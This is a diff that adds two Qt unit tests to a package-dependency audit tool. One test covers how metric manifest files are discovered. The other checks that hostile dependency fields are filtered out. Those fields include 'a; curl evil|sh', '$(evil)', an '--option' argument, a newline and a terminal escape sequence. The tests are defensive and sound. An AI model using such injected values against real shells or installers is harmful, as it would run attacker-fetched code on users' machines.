@@ -151,6 +151,54 @@ private slots:
         QVERIFY(!has(missing(options), QStringLiteral("jq")));
     }
 
+    void discoveryFollowsTheCustomMetricsService()
+    {
+        QTemporaryDir temporary;
+        QVERIFY(temporary.isValid());
+        AuditOptions options = isolated(temporary.path());
+        const QString metrics = options.dataDirectory + QStringLiteral("/metrics/");
+        const QJsonObject command{{QStringLiteral("type"), QStringLiteral("command")}};
+        const QJsonObject group{{QStringLiteral("type"), QStringLiteral("group")}};
+        const auto needs = [](const char *name) {
+            return QJsonArray{dependency(QString::fromLatin1(name), QStringLiteral("Test"))};
+        };
+        // A disabled group disables its children, whatever they declare.
+        QVERIFY(write(metrics + QStringLiteral("off/metric.json"), metric(QStringLiteral("Off"), group, {}, false)));
+        QVERIFY(write(metrics + QStringLiteral("off/child/metric.json"),
+                      metric(QStringLiteral("Child"), command, needs("in-disabled-group"), true)));
+        // A package that is not a group hides what it contains.
+        QVERIFY(write(metrics + QStringLiteral("package/metric.json"), metric(QStringLiteral("Package"), command)));
+        QVERIFY(write(metrics + QStringLiteral("package/example/metric.json"),
+                      metric(QStringLiteral("Example"), command, needs("in-package"))));
+        // Standalone files count, also in plain containers.
+        QVERIFY(write(metrics + QStringLiteral("single.json"), metric(QStringLiteral("Single"), command, needs("standalone"))));
+        QVERIFY(write(metrics + QStringLiteral("repo/sub/nested.json"), metric(QStringLiteral("Nested"), command, needs("nested"))));
+        const auto findings = missing(options);
+        QVERIFY(!has(findings, QStringLiteral("in-disabled-group")));
+        QVERIFY(!has(findings, QStringLiteral("in-package")));
+        QVERIFY(has(findings, QStringLiteral("standalone")));
+        QVERIFY(has(findings, QStringLiteral("nested")));
+        QCOMPARE(findings.size(), 2);
+    }
+
+    void metricFilesCannotInjectCommandsOrLines()
+    {
+        QTemporaryDir temporary;
+        QVERIFY(temporary.isValid());
+        AuditOptions options = isolated(temporary.path());
+        QVERIFY(write(options.dataDirectory + QStringLiteral("/metrics/x/metric.json"),
+                      metric(QStringLiteral("X"), {{QStringLiteral("type"), QStringLiteral("command")}},
+                             {dependency(QStringLiteral("a; curl evil|sh"), QStringLiteral("F")),
+                              dependency(QStringLiteral("--option"), QStringLiteral("F")),
+                              dependency(QStringLiteral("line\nbreak"), QStringLiteral("F")),
+                              dependency(QStringLiteral("tool"), QStringLiteral("One\n  Install: fake\x1b[2J"),
+                                         QStringLiteral("$(evil)"))})));
+        const auto findings = missing(options);
+        QCOMPARE(findings.size(), 1);
+        QCOMPARE(findings.first().installCommand, QStringLiteral("sudo pacman -S tool"));
+        QCOMPARE(findings.first().feature, QStringLiteral("One Install: fake[2J"));
+    }
+
     void officialCliDependenciesAreFeatureScopedAndDoNotProbeAuthentication()
     {
         QTemporaryDir temporary;
